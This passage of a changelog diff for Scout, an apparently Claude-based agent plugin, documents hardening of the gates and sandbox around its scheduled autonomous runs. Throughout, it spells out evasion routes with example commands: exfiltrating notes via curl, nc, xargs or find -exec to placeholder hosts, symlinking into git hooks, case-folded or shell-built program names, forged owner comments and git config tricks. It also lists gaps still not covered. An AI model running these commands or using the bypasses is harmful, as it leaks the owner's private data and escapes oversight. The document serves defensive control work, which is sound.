+  - `python -m http.server` (`-mhttp.server`, `-um http.server` too) from the vault, or with `-d knowledge-base`: it serves the KB.
+- **The same sends through another command are judged too:**
+  - a sender `find -exec` runs (`find docs -exec curl -d @knowledge-base/x.md URL \;`, `-exec sh -c 'curl …'`, `-exec env curl …`, `-exec timeout 5 curl …`);
+  - one whose file is in the command's own variable or array (`D=@knowledge-base/x.md; curl -d "$D" URL`, `args=(-d @…); curl "${args[@]}"`, `args+=(…)`);
+  - one `xargs` hands its file to (`echo knowledge-base/x.md | xargs -I% curl -T % URL`, `xargs -I{} sh -c 'curl -T {} URL'`);
+  - a curl config or an sftp session the command feeds on stdin (`curl -K - <<< 'upload-file = knowledge-base/x.md'`, `-K /dev/fd/0`, `{ echo …; } | curl -K -`, `curl -K <(echo …)`, `sftp host <<< 'put knowledge-base/x.md'`, `sftp host:folder <<< …`), following the session's `lcd` and reading `put -r` as a whole folder.
+- What the command doesn't show is recorded as `program_path` (denied once `DENY_UNRESOLVED_READS` is on): a curl or wget config file, a curl variable from a file or the environment, an sftp batch file, a config or a session from a pipe the gate can't read, a range with more paths than it judges, and a `CURL_HOME`, `WGETRC` or `HOME` the command sets for curl or wget.
+- A labelled read piped in (`scoutctl kb read … | curl -d @-`) is still allowed: stdin is not a file, and the outbound rules judge it. Stdin from a note (`nc host 80 < knowledge-base/x.md`) and scp/rsync sources were already denied.
+- Not judged: files a program reads but doesn't send (`--cert`, `--key`, `--cacert`, `--hsts`, `--alt-svc`, wget's certificate options), and aws, gsutil, mail, mutt, lftp, ftp, tftp and aria2c.
+- **No run or script can write the Lab's weights cache, and its fetch follows no link** (`engine/scout/lab/weights.py`, `engine/scout/kb/hook_paths.py`, `engine/scout/lab/sandbox.py`). `~/Library/Caches/Scout/lab-weights` (and the `Scout` folder's own name above it) is protected in both the hook layer and the run sandbox's kernel profile, and the experiment sandbox denies writes to the whole cache. The detached supervisor, which fetches unsandboxed as the owner, opens every folder from `Scout` down with `O_NOFOLLOW`, creates, renames and removes files relative to those folders, and checks that each folder resolves inside the cache: a symbolic link anywhere in the cache fails the fetch with an error naming it. Reading the cache stays allowed.
+- **The owner's Hugging Face login is one of Scout's secrets** (`engine/scout/kb/hook_paths.py`, `engine/scout/sandbox/profile.py`, `engine/scout/lab/sandbox.py`). `token` and `stored_tokens` in `~/.cache/huggingface` (and under `$XDG_CACHE_HOME`, `$HF_HOME`, and `$HF_TOKEN_PATH` when set) can't be read or written by a scheduled run, in the hook layer or the kernel profile, nor read by an experiment's script. The Lab's weights fetch still reads the token outside every run.
+- **A scheduled run never acts as the owner in the Lab** (`engine/scout/lab/cli.py`, `engine/scout/kb/live_run.py`). In a run, `scoutctl lab approve|reject|pause|resume|close|reopen|veto`, `lab experiment stop`, and `lab comment` by any author but `scout` are refused by the engine and denied by the run's Bash gate (for `lab comment`, unless every `--author` token, in either spelling, is exactly `scout`). A run relays an owner's inbox idea under Scout's own name, quoting it: `lab comment <slug> --author scout --relayed-from inbox.md --text '…'`. Only comments the owner writes outside runs (the app or the CLI) count as owner steering. `scout.lab.ops.comment`, `owner_verb`, `experiments.veto` and the owner's comment record refuse in a run themselves too, by `scout.sandbox.broker.scheduled_caller` (#837): not the environment alone, but also a sandboxed process, an unreadable process table, and a scheduled run's wrapper among the process's ancestors, so a run that scrubbed `SCOUT_MODE` inside python or started a child with an empty environment is still refused. A process a run detached from its wrapper and ran outside the run's sandbox gets past that check. A line a run writes into a thread file directly, attributed to the owner, is caught when it is read (next entry).
+- **Owner comments in the Lab are verified when they are read, and a forged one is plain text** (`engine/scout/lab/vouch.py`, `engine/scout/lab/summary.py`, `engine/scout/lab/ops.py`, `engine/scout/scripts/bootstrap_doctor.py`, `phases/research/research-targets.md`). `scoutctl lab comment` (and the app, through it) records a hash of each owner comment (thread, the question or experiment it sits under, author, stamp, text) in `lab-owner-acts.jsonl` in the run brokers' owner folder, which no run can write, before writing the comment. `lab show --json` and `lab list --json` mark every comment `verified`; one the record doesn't vouch for (hand-written, copied under another question, or edited) isn't owner steering: it doesn't count in `unanswered_comments`, can't stand in for the owner's comment when a run drops a question, and is listed apart (`unverified_comments`). The research brain acts on verified comments only, and `scoutctl doctor` warns about unverified ones. No file is changed. The record is per Mac, so owner comments written on another clone, or typed by hand in an editor, read as unverified here: post them again through the app or `scoutctl lab comment` and delete the hand-typed line. A record that isn't this user's own regular file, is writable by others, or is a hard link vouches for nothing (fail closed), and `scoutctl doctor` says so. Not covered: a comment the owner deleted (by hand, or with the KB browser's edit, delete or rename of a Lab page) can be pasted back by a run and reads as verified again, because no deletion goes through the engine to record it; and a new thread that reuses a deleted or renamed thread's slug reads the old rows as verified for the same comment lines.
+- **No run can plant the owner's state folder** (`engine/scout/kb/hook_paths.py`, `engine/scout/safe_write.py`, `engine/scout/lab/vouch.py`). `~/.local`, `~/.local/state` and `~/.local/state/scout` are each protected as their own name (no make, link, rename or removal of that name) in the hook layer and the run sandbox's kernel profile, under every home, so a run can't put a link where a missing one should be and take an owner store's next write. The Lab's comment record is reached through every folder from the account's home opened without following a link (`safe_write.nofollow_dir`): a link anywhere on the way makes a write refuse and a read verify nothing. With the run sandbox off (`SCOUT_RUN_SANDBOX=off`), the hook layer alone doesn't stop a Bash `mkdir`, `tar`, `ditto` or `rsync` from planting `~/.local`.
+- **The test suite's stand-in for the account's home is honoured only in the owner's processes** (`engine/scout/kb/hook_paths.py`, `engine/scout/sandbox/broker.py`). `SCOUT_TEST_ACCOUNT_HOME` was gated on the environment alone, so a run could start a child with `SCOUT_MODE` unset and the variable pointing at a folder of its own, and that child would read the Lab's comment record from there. It is now ignored, as the owner's writes are refused, in a sandboxed process, under a scheduled run's wrapper, or when the process table can't be read; the check runs once per process.
+- **A scheduled run can't write through a link it made earlier in the same command** (`engine/scout/kb/live_run.py`).
+  The run gate judged a write by its spelling and resolved only links already on disk, so a command that first
+  made a link and then copied or extracted through it wrote wherever the link pointed: `ln -s ~/code/repo /tmp/s
+  && tar -xf a.tar -C /tmp/s` into a repository's root, `ln -s repo/.git/hooks h && cp x h/pre-commit` into its
+  hooks (round-2 security review of #842). The links a command makes (`ln` and `gln`, symbolic or hard, `link`,
+  `cp -s` and `cp -l`) are now kept, and a later write, copy, extract, split or removal whose path crosses one is
+  judged at the link's target too, through chains of links of any length and `..`, with a symlink's relative
+  target read from its own folder. A link made through or inside an earlier one is kept where that one points,
+  and a copy or move (`cp -R|-a|-P`, `mv`, `rsync -a`, `ditto`) takes along the links it carries, made in the
+  command or already on disk. A link and a later path match however each is spelled: from the session's folder or
+  absolute, with the variables and defaults the gate's own judge fills in (`${x:-h}`), in any letter case, with
+  `..` through a folder the command made, or through a folder already on disk under another name (`/tmp` is
+  `/private/tmp`); a glob or brace that may name a made link, resolved or as spelled (`/t?p/x`), is refused, and a
+  quoted name (`"b (copy)"`) is read literally. A command that makes a link, or extracts, is walked a second time,
+  so a write before the link in a loop's text is judged through it too. A write inside a folder the command
+  unpacked an archive into (`tar`, `unzip`, `7z`, `cpio`, `pax`, `scp`, `ditto -x`, `hdiutil attach`, `rsync` from another host), earlier in
+  the command, or anywhere in one whose parts may run again or at once (a loop, a trap, a later part of a
+  pipeline, a process substitution, `eval`, `xargs`, `find -exec`), is refused with its own reason, since what lands there, links
+  included, can't be known; removing or moving a file the archive left directly in that folder still passes. A
+  destination with a trailing slash (`ln -sfn x h/`) is followed even with `-n`, as BSD `ln` does. The command after
+  a `|&` is judged too: the gate read its first word as `&` and skipped it, before this change as well.
+  Refused as well: a write through a link whose target the gate can't work out (`ln -s "$(pwd)" s`), and a command
+  that makes more than 64 links, whose paths lead to more than 256 places, whose link matching runs past 250,000
+  comparisons, or whose copies would read more than 4,096 entries looking for links (each folder on disk read once,
+  however it is spelled; past that, what they copy is unknown): a link pointing inside itself, a loop of `ln` or
+  `cp -R` over hundreds of values, or copies of a node_modules-sized folder held the hook past its timeout
+  (security review of #856). Removing or renaming the link itself (`rm s`, `mv s t`) isn't judged at its target.
+  Not covered: links made by an inline program (`python3 -c 'os.symlink(…)'`, `perl`, `ruby`) or zsh's `zf_ln`,
+  `rename`, and an `ln`, extract or write behind a launcher (`env`, `timeout`, `xargs … sh -c`, `find -exec sh
+  -c`), whose command the gate doesn't walk until the launcher unwrapping in #855 lands.
+
+## [0.18.26] - 2026-11-30
+
+### Changed
+- **A front-page section with nothing left keeps its heading and one bullet, `- None right now.`**
+  (`templates/docs/kb-page-standard.md`, `phases/core/kb-management.md`). The standard said to write
+  "None right now." rather than drop a section, but not in what form, and the v0.18.25 KB-writing gate
+  failed a run that answered the page's last open question and wrote "None open." as a paragraph in its
+  place. The KB-writing gate's `front_page_no_narration` check (`engine/tests/eval/harness/checks/kb_writing.py`)
+  accepts that bullet for an emptied section and fails a dropped section, a bare heading or a sentence,
+  with a detail that names the expected bullet. A one-line "none" bullet in other words (`- None open.`)
+  passes with a note, since it is neither narration nor regrowth. Real narration fails as before.
+  `_None right now._` written as a line now fails too: it is a paragraph.
+- **The plugin manifest is ready for Anthropic's plugin directory** (`.claude-plugin/plugin.json`). The
+  directory builds a listing from `plugin.json`, so the manifest now states the publisher as "Raven Scout"
+  (with the org's GitHub URL), `license: MIT`, a listing icon (`.claude-plugin/icon.png`, the app's 512 px
+  icon), and a shorter description that says what Scout does and that its output stays on your machine.
+  It also lists under `network.hosts` the hosts Scout's own code reaches outside Claude and your
+  connectors: GitHub (self-update and release notes), astral.sh and PyPI (installing the engine), and the
+  optional Linear, Slack and Telegram integrations. That field is a disclosure shown on the listing; it
+  doesn't allow or block anything. Both marketplace manifests name "Raven Scout" as owner and author too.
+  - The README gains a short *What Scout runs, reads and sends* section: the launchd agents and their
+    `--permission-mode auto` sessions, where data is read from and written to, every host Scout's own
+    code contacts (the opt-in ones marked), and that nothing goes to the maintainers. The directory shows
+    the README as the listing's description and asks it to disclose exactly this.
+
+## [0.18.25] - 2026-11-30
+
+### Upgrade notes
+- **Scheduled runs now start with `GIT_CONFIG_GLOBAL` set, once this release is installed and the vault upgraded**
+  (`templates/run-*.sh.tmpl`). Each runner exports `GIT_CONFIG_GLOBAL=<your home>/.gitconfig` before Claude
+  starts. That is the file git reads anyway, so git behaves as before, but a session command that points HOME
+  elsewhere can no longer hand git a config that turns the commit hook off. The runner leaves it unset when
+  pinning would change what git reads:
+  - `preset`: GIT_CONFIG_GLOBAL is already set (the eval harness's `/dev/null`, or your own);
+  - `xdg`: your account also has an XDG git config (`$XDG_CONFIG_HOME/git/config` or `~/.config/git/config`),
+    which git reads as well;
+  - `include`: your `~/.gitconfig` includes another file (`[include]` or `[includeIf]`): a `~` path in it, or
+    in a file it includes, follows HOME even when pinned;
+  - `home`: HOME at launch isn't your account's home;
+  - `unknown`: the runner couldn't look your home up.
+
+  Which one happened is in each run's log (`=== git config: pinned ===`, or the reason) and in its
+  `.scout-logs/run-outcomes.jsonl` row (`git_config_pin`). GIT_CONFIG_NOSYSTEM isn't set, so the system git
+  config (a credential helper, say) is read as before.
+
+### Added
+- **`scoutctl kb edit <path> --ops -`: a scheduled run changes a KB note by rule, in place of a python script**
+  (`engine/scout/kb/edit.py`). Runs edited notes about once per run with python heredocs, which the read gate
+  can't tell apart from a program that sends the note's text elsewhere (found in #824's replay). The
+  command takes a JSON list of operations, applied in order: a literal `replace` and a `regex` replace, each
+  with the number of matches the note must hold (`count`, default 1, or `"all"`) and `first` to replace only
+  the first; `insert` at the end or start of the section under a heading (`create` adds a missing one), or
+  right after or before the one line holding an anchor; `append`; set or remove a top-level `frontmatter` field
+  (the block must read back with only that field changed); and a one-file unified-diff `patch`.
+  - One call edits up to 10 notes (`--ops` maps each path to its list, with no `<path>`): about a third of the
+    runs' scripts changed 2 or 3 notes.
+  - All operations, on every note, apply or nothing is written (exit 1, naming the op and why): every new text
+    goes to a synced temp file beside its note first, and the renames happen only once all are ready and no
+    note has changed meanwhile. If a rename still fails part-way, it exits 4 and says which notes were
+    written, so a run reads them before running it again. Folders are opened from the vault down without
+    following a symlink. A regex op, and a patch's search for where a hunk goes, stops after 2 s. `--check`
+    reports without writing.
+  - It prints counts and status only: never the note's text, a pattern, a heading or an `--ops` key. The
+    operations come only on stdin (`--ops -`), at most 1 MiB, and a key named twice is refused.
+  - A scheduled run edits only the vault in `SCOUT_DATA_DIR`, which must hold `scout-config.yaml`; a `--repo`
+    naming another folder is refused (exit 3), so the run can't pick the frame the rules are judged in.
+  - Only `owner` and `autonomous` edit, only notes whose vault path starts with `knowledge-base/` or
+    `action-items/context/`, never a file the write gate protects (a hard-linked note included), and never in
+    a way that changes the note's privacy label, except making it private (exit 3). The commit's privacy check judges the edit as it judges
+    one made with the Edit tool.
+  - `phases/core/privacy.md` and the read gate's deny message point runs at it.
+- **Run health counts the KB edits runs still make with interpreter scripts** (`kb.interpreter_edits`, a note):
+  how many `kb_read_gate.kb_edit` events each of the last 10 runs left, and, once they stop, how long ago the
+  last one was, for 14 days. The read gate doesn't refuse those scripts in this release.
+- **Groundwork for Codex CLI and Gemini CLI as run runtimes** (`engine/scout/agent_runtimes/codex.py`,
+  `gemini.py`). Each adapter knows where its CLI lives, its version, the launch line a scheduled run would
+  use, its model ids and how it fails; codex also reads `codex login status`. Neither is registered, so no
+  run can choose them yet: they join with their gate translation, probe and sandbox carve-out (findings §8.3).
+
+### Fixed
+- **A scheduled run can no longer get past the run gates by changing a program name's letter case**
+  (`engine/scout/kb/raw_read.py`, `engine/scout/kb/live_run.py`, `hooks/prefilter.sh`). On macOS's default
+  case-insensitive disk, `FIND`, `RG`, `NOHUP`, `SETSID`, `XARGS`, `GIT` and `PYTHON3` run the real programs, but
+  the gates matched program names as spelled, so `NOHUP sleep 100`, `FIND . -name a.md` and `RG foo .` from the
+  vault root, `echo knowledge-base/a.md | XARGS cat` and `GIT -c core.hooksPath=… commit` were allowed.
+  - The gates now compare every program name case-folded the Unicode way (NFKC and full case folding, as APFS
+    compares names, so `ﬁnd` with the ﬁ ligature, `xargſ` and `ſh` with the long s, and `ßh` are find, xargs, sh
+    and ssh), after the shell's quoting is removed (`'NOHUP'`,
+    `\NOHUP`, `NO''HUP`) and its folder dropped (`/usr/bin/NOHUP`), and through prefixes such as `/usr/bin/nice`,
+    `COMMAND` and `TIME`. On macOS `/usr/bin/command` and `/usr/bin/time` run the word after them, as the builtins do.
+  - A shell builtin or keyword keeps its spelling (`cd`, `exec`, `eval`, `for`), since the shell only knows
+    those in lower case: `CD knowledge-base` runs `/usr/bin/cd` in a child process and changes no folder. Paths
+    and arguments are never folded, so `echo FIND` and `git commit -m 'NOHUP note'` are still allowed.
+  - Git's subcommand and `scoutctl` are matched in any letter case too. Git itself refuses `git COMMIT`, so this
+    can only over-deny.
+  - The shell pre-filter checks the same program words in any letter case, on the command as written and with
+    its quotes and backslashes removed, so these calls now reach the Python gate. grep can't fold Unicode, so a
+    run's command with any byte outside printable ASCII (or a JSON `\u` escape) now goes to the Python gate too.
+- **A scheduled run's program can't be hidden in a word the shell builds as the command runs**
+  (`engine/scout/kb/live_run.py`, `engine/scout/hooks/kb_read_gate.py`). The run gate knew a program by the
+  text of its command word, so `c=re; c+=ad; $c HOM? <<< h`, `rea? HOME` (once a file named `read` exists),
+  `$(echo daer | rev) HOME`, `${(L)c}` or `f(){ "$@"; }; f $c …` got past every rule: run env, detach, the
+  commit hooks, HOME and KB reads. Now a variable set to a plain word once earlier in the same command is
+  judged as that program (`S=scripts/scoutctl; $S kb …` stays allowed), as is a value of `$HOME`, `$PWD` or `~`
+  and plain text, an array of plain words (`cmd=(git status); "${cmd[@]}"`), and a `for` loop over plain words,
+  judged once per word. A function call is judged as its body with the call's arguments put in, with the
+  variables the command has set so far; `sh -c "$c"` and `eval "$c"` as the command `$c` holds. Every other
+  built word is denied with its own reason: a glob or brace list, a command substitution or backtick, a zsh
+  flag or modifier, a variable assigned twice, with `+=`, by `read`/`typeset -l`/`set -A`/`${x:=…}` or to a
+  glob, one the command never sets, and `$1` outside a function body the gate can read (a hook such as
+  `command_not_found_handler`, an anonymous or quoted-name function, `set -- …; "$@"`). Three shapes runs do
+  use (a loop over words that aren't plain, a variable assigned a substitution or other variables, `$@` or `$1`
+  as a function body's program) are judged as a program the gate can't name: as git and each program that
+  writes files, as one that may read each operand it is given (a folder's files too), and as one that may set
+  a variable an operand names (`HOME`, `HOME=x`, or a name built at run time). One that reaches a KB note,
+  Scout's secrets, a hook, HOME, XDG_CONFIG_HOME, a GIT_CONFIG_* variable or a run variable is denied.
+  Otherwise they are allowed, and recorded as a `kb_read_gate.unresolved_command_word` event with their kinds,
+  never the command, until `DENY_UNRESOLVED_COMMAND_WORDS` is turned on. A name `hash`, `alias`,
+  `commands[…]`, `functions -c` or a definition without a readable body made a program is judged that way
+  too. After `.`, `source` or `autoload` a command word is judged as it reads and recorded (`sourced_function`),
+  since the file may have defined it. A function shares the caller's variables unless it makes one `local` (from
+  that line on; zsh's `typeset -x` is global), so what a call sets reaches the caller: a plain value joins the
+  ones the variable may hold, anything else makes it "computed". `trap 'cmd' EXIT` is judged as the command it
+  runs, and `bash -eo pipefail -c …` as its script. Over 281 scheduled runs, one call is newly denied: a program picked by
+  `$( … )`.
+- **A scheduled run can't unset, unexport or override git's config variables** (`engine/scout/kb/live_run.py`,
+  `hooks/prefilter.sh`). `unset GIT_CONFIG_GLOBAL`, `env -u`, `export -n`, `typeset +x`, `read`, `+=`,
+  `${GIT_CONFIG_GLOBAL:=…}` and quoted or escaped spellings (`GIT_CONF''IG_GLOBAL=x git commit`) are denied like
+  `GIT_CONFIG_GLOBAL=x`. `export GIT_CONFIG_GLOBAL` and reading it stay allowed. The quoted spellings used to
+  end in the shell filter without reaching the gate.
+- **A scheduled run's git read of a KB note is judged by the repository paths git reads** (new
+  `engine/scout/kb/git_read.py`; `engine/scout/hooks/kb_read_gate.py`, `engine/scout/kb/live_run.py`,
+  `hooks/prefilter.sh`). The KB read gate matched git reads by their text, so `git -C action-items show
+  HEAD:./context/x.md`, `git -C action-items diff HEAD -- context/x.md`, `git -C action-items log -p context/`
+  and `git -C action-items grep x context/` got through. Now a git call that prints file contents (`show`,
+  `cat-file -p`, `diff`, `log -p|--patch|--follow|-L`, `grep`, `blame`, `archive`, `format-patch`, `difftool`,
+  `add -p` …) is judged from the folder git runs in: the shell's, then each `-C` in turn, with
+  `--git-dir`/`--work-tree` and `GIT_DIR`/`GIT_WORK_TREE` choosing the repository and its top as git does. A
+  `<rev>:<path>` is a path in the commit's tree (`./x` and `../x` from that folder, `x` and `:/x` from the top), a
+  pathspec covers everything below it (a wildcard crosses folders, as in git), and `git grep`/`git archive` with
+  no path read everything below the folder; `git grep`, `git archive` and a two-tree `git diff` read all of a
+  `<rev>:<folder>` (`git grep x HEAD:`). A pathspec made only of exclusions (`:!docs`, `:(exclude)docs`) reads
+  everything else: below the folder for `grep` and `archive`, the whole tree otherwise, as git does. Inside `.git`
+  git works from the top (`git -C .git grep x HEAD`). Folders count by file identity, so letter case and symlinks
+  don't matter (a folder made earlier in the same command is compared by its spelling), and only the vault's own
+  repository holds the KB (a linked worktree of it too, and the vault's git folder with another work tree).
+  Names-only calls (`git status`, `git log --oneline`, `git diff --stat`, `git show --stat`) stay allowed.
+  Two kinds are recorded in the
+  `kb_read_gate.unresolved_read` event rather than denied, each behind its own switch in `kb_read_gate.py` (off):
+  a git read from a folder, repository or path the gate can't work out (`git_unresolved`,
+  `DENY_UNRESOLVED_GIT_READS`), and a content read of the vault's repository with no path to bound it, such as
+  `git diff`, `git show HEAD` or `git log -p` (`git_whole_repo`, with the subcommand in the event's
+  `git_whole_repo` list, `DENY_GIT_WHOLE_REPO_READS`); `git show --stat <object id>` (it may be a blob) counts
+  as one, and `… | xargs git cat-file -p` (objects from stdin) as unresolved. The shell pre-filter now sends to
+  the gate any `--git-dir`, `--work-tree`, `GIT_DIR` or `GIT_WORK_TREE`, every git subcommand that prints file
+  contents (`show`, `diff`, `log`, `grep`, `blame`, `archive`, `cat-file`, `stash show`, …, so `git log --oneline`
+  and `git diff HEAD~3` reach it too and are allowed there), the `-p`/`-v` hunks of `add`, `checkout`, `reset`,
+  `restore`, `commit`, `status` and `stash`, and an exclusion pathspec, also when quotes, backslashes, a tab or a
+  line break spell git's words (`git 'log' -p -- .`, `g\it grep x`). Short pathspec magic is read in any order
+  (`:/!docs`, `:!:docs`). The commands git runs for you (`rebase -x|--exec`, `bisect run`, `difftool
+  -x|--extcmd`, `submodule foreach`, `filter-branch` filters, a `GIT_PAGER` or `PAGER` the command sets) are
+  judged as if run directly, and a variable naming git (`G=git; $G archive HEAD`) is worked out. A git read after
+  the command links, moves or copies folders (`ln -s`, `mv`, `cp`, `git worktree add`, `git clone`), or from a
+  folder not on disk, is recorded as `git_unresolved`, and denied when the command names the vault or a KB folder
+  or copied the vault's repository (`git worktree add`, `git clone .`). `git merge-tree` reads all of a
+  `<rev>:<folder>`, `git merge-file -p` the files it names, and `git request-pull -p` the whole repository. Git's
+  subcommand is compared in any letter case, as a case-insensitive disk runs it (`git ARCHIVE`, with `GIT`/`Git`
+  from the program-name folding). Options that hold a command are read as git reads them, by any prefix of their
+  name and in a cluster of short flags (`--exe`, `-qx`), and the transports' `--upload-pack`/`-u` and
+  `--receive-pack`/`--exec` count too, as do `GIT_SSH_COMMAND`, `GIT_PROXY_COMMAND` and `GIT_EXTERNAL_DIFF`. Each
+  such command goes through the same checks as a shell command run directly, from git's folder. `clone`/`init
+  --template`, an `ext::` URL, `GIT_SSH`, `GIT_ASKPASS`, `SSH_ASKPASS`, `GIT_ALLOW_PROTOCOL` and the
+  `core.gitProxy` and `protocol.*` settings are denied in a run. A link's target is read from the link's own
+  folder (`cd ~ && ln -s Vault V2`, `ln -s . self`), and a bundle or a push of the vault's repository into a
+  folder counts as a copy of it. A cluster of short flags stops at one that takes a value (`-Xx -x 'cmd'`). A
+  config key that makes git run a command is refused in a run by its name's ending, in any section
+  (`remote.x.uploadpack`, `remote.x.receivepack`, `*.cmd`, `*command`, `*.program`, `*.path`, `*.browser`, …),
+  plus `gc.recentObjectsHook`, `core.alternateRefsCommand` and `interactive.diffFilter`; a test checks the
+  list against `git help --config`. A link to a glob, or to a target the gate can't work out, counts as one
+  that may be the vault. In a run, `git config` writes, `-c` and `--config-env` may set only a reviewed list of
+  plain keys (`user.*`, `color.*`, `advice.*`, `pull.rebase`, `push.default`, `branch.*.remote`, `remote.*.url`,
+  …; `live_run.CONFIG_ALLOWED`), and only in the repository's own config: `--global`, `--system`,
+  `--worktree` and `--file` writes are refused for every key, so a run never changes the user's `~/.gitconfig`.
+  Any other key, and a section renamed or removed unless it is a plain one, is refused, and a test checks every
+  key `git help --config` lists against the list. An option's value may be
+  `--`, as git allows (`git rebase -s -- -x 'cmd'`). A git subcommand that isn't git's own (an alias, or a typo
+  `help.autocorrect` may run) is refused in a run, as are `send-email`, `instaweb`, `imap-send` and `daemon`;
+  `git grep -O` counts as a command git runs; and a repository whose `core.worktree` is the vault, or a folder in
+  or above it, holds the KB.
+- **In a scheduled run, git is an allowlist** (new `engine/scout/kb/git_allow.py`). Fifty runs used only `log`,
+  `config` reads, `show`, `status`, `diff`, `add` and `remote`, with display options, so a run may use those and a
+  few more read forms (`rev-parse`, `ls-files`, `branch`/`tag` listings, `describe`, `merge-base`, `rev-list`,
+  `shortlog`, `--version`), each with a listed set of options spelled out in full (no prefixes) and at most
+  `-C <dir>` and `--no-pager` before the subcommand. Any other subcommand, option or global option (`-c`,
+  `--exec-path`, `-p`), and any git call in a command that sets a `GIT_*` variable, an editor or pager, or zsh's
+  command table (`commands`, `functions`, `alias`, `hash`), is refused with a message naming the forms a run may
+  use. A plain `git commit` is allowed in the vault's own repository with `-q`, `-a`, `--allow-empty`, `-o`/`--only`,
+  `-i`/`--include`, a message
+  (`-m`, repeatable, or `-F`, whose file is judged as a read) and paths, and nothing else (`--no-verify`, `--amend`,
+  `-c`/`-C`, `--template`, `--fixup`, `-S`, `--author`, … are refused); the commit hook judges what it commits. `log`
+  also takes the pickaxe and match options (`-S`, `-G`, `--pickaxe-all`, `-i`, `-F`, `--all-match`). A change to
+  `PATH` (or zsh's `path`) is judged by where `git` then resolves: a folder put first that holds a git other than
+  the system's, one the gate can't read, or one the command names elsewhere (it could put a git there) is
+  refused, so a prelude's `export PATH="$HOME/.local/bin:$PATH"` passes; a `PATH` or `path` word counts only when
+  assigned or named to a builtin that sets it (`grep path` is data). Quoted text (a commit message) is no
+  setting to these checks, unless a quoted word starts with a watched name (`export "GIT_DIR=x"`). The
+  engine-change flow stays, narrowly: `git clone` of Scout's own remote (spelled out, or as `git-setup.md`'s
+  substitutions print it, which the gate works out from `engine.json` and the engine checkout's origin) into
+  `~/.scout-worktrees/<name>`, with no options but `-q`; then `switch -c`/`checkout -b scout/<name>`, `commit -m|-F`
+  and `push -u origin scout/<name>` only in a repository whose top is under `~/.scout-worktrees` and has no tie to
+  the vault's, whose config runs nothing and whose origin is Scout's (a push: that one refspec, no `--force`,
+  `--mirror`, `--all`, `--tags`, `-o`). A refused form's message names the flow, and the wrap notification as the
+  fallback. `git config`
+  may only read (`<key>`, `--get`, `--get-regexp`, `--list`, `get`, `list`) or set `user.email` and `user.name`
+  in the vault's own repository (Step 0 of every run outside the write sandbox). A word the shell fills in before
+  `--` must be one the command sets (`X=-p; git log $X` is read as `-p`), and a glob, brace list, zsh array or
+  `xargs` input there is refused, since it may make an option. The content-read judging stays for the allowed
+  forms. A repository other than the vault's whose own config runs a command (fsmonitor, a filter, textconv, an
+  external diff, a credential helper for `remote`; Git LFS's filters and fsmonitor's `true` excepted), or holds
+  an `includeIf`, is refused: a run can build one by hand with a `.git` file. Such a repository's
+  `<rev>:<path>` and pathspecs that name a KB path are refused too, since it may hold the vault's history. The
+  repository search now reads config files as git parses them (`git config --file … --list`), so comments,
+  quotes and continued lines in `core.worktree` count, and it finds bare repositories and git folders. The shell
+  pre-filter sends every git call to the gate.
+- **Review round 7 of the run's git allowlist.** The engine-change flow's clone must be one `git clone` made: its
+  own `.git` folder, only the config keys a clone and `push -u` write (no push refspec, pushurl, `url.*` rewrite or
+  `core.hooksPath`), no hook, no alternate into the vault or copy of its objects; and a push sends a branch that
+  descends from `origin/main`, adds no root commit and changes only paths under folders `origin/main` has, none a
+  KB path. A run's shell writes inside a `.git` below `~/.scout-worktrees` are refused, by resolved path and in any
+  letter case. A branch or refspec with a `$` left after substitution is refused, and the clone's source must be
+  the engine checkout's own origin (`$ROOT`), with no URL rewrite. A repository other than the vault's that holds
+  its history (a fetch from it, an alternate, a copy of `.git`) is refused, and so is one with a hook git would run
+  for the call (`post-index-change` on `add` and `status`, …), in its `hooks/` or `core.hooksPath`. A names-only
+  `git show` of a blob, by any id (`67de3`, `<id>^{blob}`), is refused; `git diff` outside a repository, or with a
+  path outside its work tree, is judged by the files it compares. `log -S/-G/--pickaxe-all` over the KB (or with no
+  pathspec) picks commits by a note's text: for a full reader (a run's, the owner's) it is allowed and recorded
+  (`git_pickaxe`, behind `DENY_GIT_WHOLE_REPO_READS`); for any other reader, or with the switch on, it is refused
+  with the pathspecs that keep it outside the KB. A `PATH` change may only reorder the run's
+  own PATH folders or add fixed system ones (`/usr/bin`, `/bin`, `/usr/sbin`, `/sbin`, `/opt/homebrew/bin`), in
+  every spelling (`path[1,0]=`, `${PATH::=…}`; `${(P)…}` is refused). `source`/`.` of stdin or a pipe is judged as
+  a shell running that text.
+- **Review round 8: a scheduled run never pushes.** The engine-change flow is now clone, branch and commit only:
+  `git push` is refused in a run, with a message to commit on `scout/<name>` in `~/.scout-worktrees/<name>` and
+  name the branch in the wrap, for the run broker (or the owner) to push as a draft PR; `phases/core/git-setup.md`
+  says so. A clone whose `.git` is a link, or that is reached through a link below `~/.scout-worktrees`, is
+  refused, and so is a shell copy, move or removal of a whole clone folder (or of `~/.scout-worktrees` itself). In
+  another repository, a rev or object the vault's own store also holds is refused, by content, and a names-only
+  `show` of a blob is refused there too. A pickaxe search with `.` and every KB exclusion counts as outside the KB.
+- **Review round 9: git under another name.** In a run, a git call is refused when the command sets `ARGV0` or
+  uses `exec -a` (git takes its subcommand from the name it runs under); any `git-*` program, or one in git's
+  `libexec/git-core`, is judged as git (`git-remote-ext`, `git-subtree`, `git-http-push` by path are refused, and
+  `git-credential-*` too, since it prints a secret), the vault's `scripts/git-safe-commit.sh` excepted; copying a
+  git binary or git's helpers elsewhere is refused, and so is running a copy of git under another name (by file
+  identity or bytes). `git request-pull` (without `-p`) is allowed: it only prints a summary.
+- **A scheduled run's copy, archive, `diff -r` or program that reads a KB note is denied like any other shell
+  read** (`engine/scout/kb/other_reads.py`, `engine/scout/kb/live_run.py`, `engine/scout/kb/raw_read.py`,
+  `engine/scout/hooks/kb_read_gate.py`, `hooks/prefilter.sh`). The KB read gate judged a reader's operands
+  only, so a note got through by way of a command whose files are something else: a copy or an archive
+  (`cp -r con* ../x; cat ../x/x.md` and `tar cf - con* | tar xOf -` from `action-items/`, `tar cf - . | tar
+  xOf -` from the vault, and `zip`, `rsync`, `pax`, `ditto`, `split`, `gzip -c` alike), `diff -rN . e`,
+  `dd if=`, `source` / `.`, and a file named in a program's text: sed's `r FILE`, awk's `getline < "FILE"`
+  (or `< f`, with `f` set in the program or by `-v`), perl's `open(…)` and the files `-n`, `-p` or `<>` read,
+  and the commands such a program runs (awk's `system()`, `"cmd" | getline` and what it prints into `sh`;
+  perl's `system`/`exec` in either form, backticks and `qx{}`; tar's `-I` and `--to-command`). A program's file
+  or command is worked out from its string literals (Perl's `q{}` too), the variables it sets to them, joined
+  strings, `@ARGV = (…)` and awk's `ENVIRON["F"]` (from a `F=…` the command sets, or the run's own). Each is
